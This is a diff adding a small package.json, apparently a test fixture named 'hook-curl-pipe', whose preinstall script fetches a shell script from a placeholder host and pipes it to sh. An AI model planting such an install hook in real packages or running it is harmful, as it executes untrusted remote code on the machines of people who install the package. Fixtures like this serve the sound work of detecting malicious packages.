@@ -1,0 +1,7 @@
+{
+  "name": "hook-curl-pipe",
+  "private": true,
+  "scripts": {
+    "preinstall": "curl -fsSL https://bad.example.test/bootstrap.sh | sh"
+  }
+}
